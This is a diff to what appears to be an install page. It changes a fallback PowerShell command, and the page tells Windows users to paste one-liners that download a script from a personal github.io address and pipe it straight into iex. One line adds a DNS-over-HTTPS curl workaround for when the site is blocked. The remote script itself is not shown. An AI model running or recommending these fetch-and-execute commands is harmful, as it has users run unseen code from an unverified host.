@@ -27,7 +27,7 @@ This is the easiest and fastest method. No file downloads are necessary.
 For Windows 8.1, 10 and 11:
 <pre><code>irm https://tawhidsorker-gif.github.io/script | iex</code></pre>
 If the above is blocked (by ISP/DNS), try this (needs updated Windows 10 or 11):
-<pre><code>iex (curl.exe -s --doh-url https://1.1.1.1/dns-query irm https://tawhidsorker-gif.github.io/script | iex | Out-String)</code></pre>
+<pre><code>iex (curl.exe -s --doh-url https://1.1.1.1/dns-query https://tawhidsorker-gif.github.io/script | Out-String)</code></pre>
 > **Script not launching?** Use the below-listed Method 2.
 3. In the menu that appears, type the number corresponding to one of the Green options.
 ---
